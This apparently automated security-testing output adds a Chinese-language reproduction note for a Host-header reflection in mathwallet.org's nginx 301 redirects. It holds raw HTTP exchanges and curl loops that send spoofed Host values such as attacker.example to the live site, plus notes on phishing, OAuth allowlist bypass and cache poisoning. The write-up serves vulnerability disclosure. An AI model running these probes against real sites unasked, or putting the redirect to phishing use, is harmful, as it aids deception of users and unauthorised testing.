@@ -1,0 +1,106 @@
+# mathwallet.org nginx 目录跳转 301 —— Location 反射 Host 头
+
+## 前置条件
+
+1. 目标由 nginx 直接提供目录/多语言路径（本例 `/en-us`、`/ko-kr`、`/static`、`/static/img`），
+   请求不带尾斜杠时 nginx 内部做 301 补斜杠。
+2. nginx 的 `absolute_redirect on`（默认开启），且 Location 用 `$host`（请求 Host 头）拼接。
+   实测 `X-Forwarded-Host` 不参与拼接。
+3. 请求方能够自行设置 HTTP Host 头：curl、代理、SSRF / 服务端请求原语、或任何把用户输入
+   带进 Host 的中间件。TLS 的 SNI 与 URL 仍保持目标域名即可（www 与 apex 证书均覆盖），
+   只改 Host 头不影响握手。
+
+## 判定（4 发，30 秒）
+
+### 1) 外域 Host —— 阳性
+
+```http
+GET /en-us HTTP/2
+Host: attacker.example
+User-Agent: Mozilla/5.0
+
+HTTP/2 301
+content-type: text/html
+location: http://attacker.example/en-us/
+```
+
+### 2) 对照：正常 Host —— 排除静态硬编码
+
+```http
+GET /en-us HTTP/2
+Host: www.mathwallet.org
+User-Agent: Mozilla/5.0
+
+HTTP/2 301
+location: http://www.mathwallet.org/en-us/
+```
+
+### 3) apex 主域同测（跳转被降级为 http）
+
+```http
+GET /en-us HTTP/2
+Host: mwapex1794286399.example
+(URL: https://mathwallet.org/en-us)
+
+HTTP/2 301
+location: http://mwapex1794286399.example/en-us/
+```
+
+### 4) 排除 X-Forwarded-Host
+
+```http
+GET /en-us HTTP/2
+Host: www.mathwallet.org
+X-Forwarded-Host: mwproof-10347.example
+
+HTTP/2 301
+location: http://www.mathwallet.org/en-us/
+```
+
+**判据**：Location 的主机名与请求 Host 完全一致，且改 Host 就改 Location ⇒ 成立。
+注意跳转 scheme 被强制成 `http://`（即使原请求是 https），构成一次降级。
+
+## curl 一把梭
+
+```bash
+T=https://www.mathwallet.org
+# 阳性
+curl -sS --http2 -D - -o /dev/null "$T/en-us" -H 'Host: attacker.example'
+# 对照
+curl -sS --http2 -D - -o /dev/null "$T/en-us"
+# 多路径批量（静态目录同样适用）
+for p in /en-us /ko-kr /static /static/img; do
+  echo "== $p"
+  curl -sS --http2 -D - -o /dev/null "$T$p" -H 'Host: attacker.example' \
+    | grep -iE '^(HTTP/|location:)'
+done
+# apex
+curl -sS --http2 -D - -o /dev/null 'https://mathwallet.org/en-us' -H 'Host: attacker2.example'
+```
+
+## 影响与边界
+
+- 任意域开放重定向：钓鱼落地页、OAuth / 支付回跳白名单绕过、邮件正文里借可信域名当跳板。
+- 必须有“控制 Host 头”的原语才可利用；正常浏览器访问无法修改 Host，所以不是
+  “发条链接即跳”的反射型开放重定向。价值主要在于与 SSRF / 服务端抓取 / 反代链路组合。
+- 缓存投毒边界：本次 36 组探测确认 www/apex 前置没有 `Age`/`X-Cache` 类共享缓存，
+  响应也无 `Cache-Control`，因此当前不能跨用户持久化投毒。换到同族带 CDN 的站点时，
+  需按“缓存键是否包含 Host”重新判定。
+
+## 失败时的常见原因
+
+- 用浏览器或普通 URL 访问：Host 固定为站点自身，永远只看到本站 Location。
+- 本地 HTTP 代理按 Host 分流，请求根本没到目标源站 → 加 `--noproxy '*'`，
+  或用 `--connect-to <host>:443:<origin_ip>:443` 固定源站并保留 Host/SNI。
+- 目标已改为相对跳转（`location: /en-us/`）或 `absolute_redirect off` → 不成立。
+- 只测了带尾斜杠的 URL（`/en-us/` 直接 200，根本不触发 301）。
+- 目标前置 CDN：边缘可能重写 Host、直接 421/400，或缓存并吞掉 301。
+
+## 本次实测原始记录
+
+- 时间：2026-11-10 04:52–04:54 UTC；执行机：平台 Windows（bash/curl，出口经本机
+  mitmproxy 127.0.0.1:21135）。
+- 原始响应头：`/opt/artex/data/tasks/251/i10347/raw/ev_h.txt`、
+  `/opt/artex/data/tasks/251/i10347/raw/cacheprobe.tsv`。
+- 证明用 Host 值：`mwproof-10347.example`、`mwapex1794286399.example`（一次性验证域名，
+  复现时换成自己的即可）。
